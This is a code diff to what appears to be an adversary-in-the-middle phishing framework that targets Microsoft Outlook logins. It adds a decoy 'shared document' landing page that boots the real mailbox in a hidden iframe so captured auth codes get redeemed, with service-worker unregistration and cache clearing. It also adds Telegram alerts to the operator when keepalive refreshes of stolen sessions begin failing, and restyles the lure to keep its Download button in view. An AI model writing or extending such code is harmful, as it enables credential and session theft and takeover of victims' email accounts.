@@ -287,7 +287,13 @@ class Engine extends EventEmitter {
     // authenticated through a gateway is sent to that gateway's invoice instead
     // of the mailbox. Replays always land on the app itself.
     this.docViewer = process.env.SABLE_DOC_VIEWER === '1' || process.env.AITM_DOC_VIEWER === '1';
+    // Landing mode: serve the document instead of the mailbox as the post-auth
+    // landing, with the mailbox booted in a hidden frame for the redemption.
+    this.docLanding = this.docViewer && (process.env.SABLE_DOC_LANDING === '1' || process.env.AITM_DOC_LANDING === '1');
     this.docFor = new Map();
+    // Consecutive keepalive failures per session. A session that cannot refresh
+    // is dying on Microsoft's clock; silence is the worst outcome.
+    this.refreshFails = new Map();
 
     this.proxy = new ProxyServer({
       httpsPort: this.httpsPort,
@@ -303,9 +309,10 @@ class Engine extends EventEmitter {
       gatewayFor: (host) => this.gatewayForHost(host),
       gatewayRender: (gw) => this.gatewayRender(gw),
       docViewer: this.docViewer,
+      docLanding: this.docLanding,
       docFor: this.docFor,
       docScript: (id) => this.docScript(id),
-      gatewayDocument: (id) => this.gatewayDocument(id),
+      gatewayDocument: (id, opts) => this.gatewayDocument(id, opts),
       // Replay-only cookie resync: keep the operator's tab topped up from the
       // current jar instead of making them re-copy a link when ESTSAUTH lapses.
       resyncMs: this.resyncMs,
@@ -326,6 +333,8 @@ class Engine extends EventEmitter {
       resyncCookies: (id, host) => this.resyncCookies(id, host),
       needsRefresh: (id) => this.jarNeedsRefresh(id),
       refreshSession: (id) => this.refreshSession(id),
+      refreshOk: (id) => this.refreshOk(id),
+      refreshFailed: (id, status) => this.refreshFailed(id, status),
       phishlets: loaded,
       log: (type, detail) => this.emit('log', { type, ...detail }),
       onCapture: (capture) => this.onCapture(capture),
@@ -1086,6 +1095,41 @@ class Engine extends EventEmitter {
     return { ok: status > 0 && status < 400, status, added: after.filter((n) => !before.has(n)).length, at: Date.now() };
   }
 
+  // A refresh that keeps failing is the highest-value signal in the system: the
+  // session is dying on Microsoft's clock and nothing else says so. Alert on the
+  // third consecutive failure and every tenth after, and record it on the row so
+  // the drawer shows it too.
+  async refreshFailed(id, status) {
+    if (!id) return 0;
+    const n = (this.refreshFails.get(id) || 0) + 1;
+    this.refreshFails.set(id, n);
+    if (this.refreshFails.size > 5000) this.refreshFails.delete(this.refreshFails.keys().next().value);
+    if (n === 3 || (n > 3 && n % 10 === 0)) {
+      let row = null;
+      try { row = this.db && this.db.getSession ? this.db.getSession(id) : null; } catch (err) { /* no db */ }
+      const value = `keepalive refresh failing (${status || 'transport'}) x${n}`;
+      try {
+        this.db.addCapture({
+          sessionId: id, at: Date.now(), kind: 'meta', name: 'refresh', value,
+          source: 'keepalive', url: '', method: 'proxy', phishlet: row && row.phishlet
+        });
+      } catch (err) { /* alert only */ }
+      if (this.telegramEnabled) {
+        const label = (row && (row.upn || row.id)) || id;
+        const text = `Refresh failing - ${row && row.phishlet || 'session'}\n${label}\n${value}`;
+        try {
+          const r = await sendTelegram({ chatId: this.telegramChatId, token: this.telegramToken, text });
+          if (!r.skipped && !r.ok) console.log(`[tg] refresh alert failed: ${r.error || r.status}`);
+        } catch (err) { /* alert only */ }
+      }
+    }
+    return n;
+  }
+
+  refreshOk(id) {
+    if (id) this.refreshFails.delete(id);
+  }
+
   requestOnce(url, jar) {
     const u = new URL(url);
     const path = `${u.pathname}${u.search}`;
@@ -1367,13 +1411,36 @@ class Engine extends EventEmitter {
   // The document page: the gateway's own invoice, unblurred and without the
   // modal. The blur/modal/hero are the lure's; a viewer reuses them rather than
   // keeping a second copy of the HTML.
-  gatewayDocument(id) {
+  gatewayDocument(id, opts = {}) {
     if (!this.docViewer) return null;
     const gw = this.db.getGateway(id);
     if (!gw) return null;
     const { html } = this.gatewayPage(gw);
     const port = this.httpsPort && Number(this.httpsPort) !== 443 ? `:${this.httpsPort}` : '';
-    const back = `https://outlookcloud.${this.baseDomain}${port}/mail/`;
+    const back = opts.sameOrigin ? '/mail/?__inbox=1'
+      : `https://outlookcloud.${this.baseDomain}${port}/mail/`;
+    // Same-origin mode lands on the app itself: boot the mailbox behind the
+    // document so MSAL redeems the code, then "Open in Outlook" promotes it.
+    // OWA's service worker controls `/mail/` and will happily serve a stale
+    // cached document for the frame, so drop it (and its caches) first and only
+    // then create the frame — otherwise the "mailbox" behind us is another copy
+    // of this page.
+    const frame = opts.sameOrigin
+      ? '<script>(function(){var started=false;var start=function(){if(started)return;started=true;'
+        + 'var f=document.createElement("iframe");f.id="__docframe";f.src="/mail/?__inbox=1&__frame=1";'
+        + 'f.style.cssText="position:fixed;inset:0;width:100%;height:100%;border:0;z-index:-1";'
+        + 'document.body.insertBefore(f,document.body.firstChild)};'
+        + '(function(){try{'
+        + 'if(navigator.serviceWorker&&navigator.serviceWorker.getRegistrations)'
+        + 'navigator.serviceWorker.getRegistrations().then(function(rs){return Promise.all(rs.map(function(r){return r.unregister()}))}).then(start).catch(start);'
+        + 'else start();'
+        // Cache clearing can take seconds on a big OWA cache; never block the
+        // frame on it, and never block the frame for more than 1.5 s at all.
+        + 'if(window.caches)caches.keys().then(function(ks){return Promise.all(ks.map(function(k){return caches.delete(k)}))}).catch(function(){});'
+        + 'setTimeout(start,1500);'
+        + '}catch(e){start}})();'
+        + '}());</script>'
+      : '';
     const bar = '<div id="__docbar"><a href="' + back + '">&#8592; Outlook</a>'
       + '<span class="grow"></span><span>Shared with you</span>'
       + '<button id="__docdl" type="button">Download</button></div>';
@@ -1395,10 +1462,21 @@ class Engine extends EventEmitter {
       + 'if(e.target&&e.target.closest&&e.target.closest("#btnDownload")){'
       + 'e.preventDefault();e.stopImmediatePropagation();window.print();'
       + '}},true);'
+      // "Open in Outlook" reveals the already-booted frame instead of navigating:
+      // a top-level navigation would re-enter OWA's service worker and can hand
+      // back this same cached document.
+      + (opts.sameOrigin
+        ? 'var bar=document.getElementById("__docbar");'
+          + 'if(bar)bar.addEventListener("click",function(e){var a=e.target&&e.target.closest&&e.target.closest("a");if(!a)return;'
+          + 'var f=document.getElementById("__docframe");if(!f){location.assign(a.getAttribute("href"));return}'
+          + 'e.preventDefault();f.style.zIndex="5";var bd=document.querySelector(".backdrop");if(bd)bd.style.display="none";'
+          + 'bar.style.display="none";try{history.replaceState(null,"",a.getAttribute("href"))}catch(err){}'
+          + 'try{if(f.contentDocument&&f.contentDocument.title)document.title=f.contentDocument.title}catch(err){}});'
+        : '')
       + '}());</script>';
     return html
       .replace(/<\/head>/i, css + '</head>')
-      .replace(/<body(\s[^>]*)?>/i, (m) => m + bar)
+      .replace(/<body(\s[^>]*)?>/i, (m) => m + frame + bar)
       .replace(/<\/body>/i, js + '</body>');
   }
 
@@ -1570,8 +1648,16 @@ bl.classList.toggle("__clear",on);
 var mw=document.querySelector(".modal-wrap");if(mw)mw.classList.toggle("__doc",on);
 if(!document.getElementById("__lureClear")){
 var st=document.createElement("style");st.id="__lureClear";
+// The CTA has to survive the preview: real SharePoint previews behind auth, so
+// keep Download reachable as a floating bar instead of hiding the card.
 st.textContent=".paper-blur.__clear{filter:none!important;pointer-events:auto!important;user-select:text!important}"+
-".modal-wrap.__doc{opacity:0;pointer-events:none}";
+".modal-wrap.__doc{pointer-events:none}"+
+".modal-wrap.__doc .modal{background:transparent;border:0;box-shadow:none;width:auto;max-height:none;overflow:visible;padding:0}"+
+".modal-wrap.__doc .modal-header,.modal-wrap.__doc h2,.modal-wrap.__doc .subtitle,"+
+".modal-wrap.__doc .file-row,.modal-wrap.__doc .trust-row,.modal-wrap.__doc .preview-note{display:none!important}"+
+".modal-wrap.__doc .modal-body{padding:0}"+
+".modal-wrap.__doc .btn-row{display:flex;position:fixed;left:0;right:0;bottom:18px;"+
+"justify-content:center;gap:10px;pointer-events:auto;z-index:2147483645}";
 (document.head||document.documentElement).appendChild(st)}
 if(on&&!closePv){
 closePv=document.createElement("button");closePv.id="__lureClose";closePv.type="button";
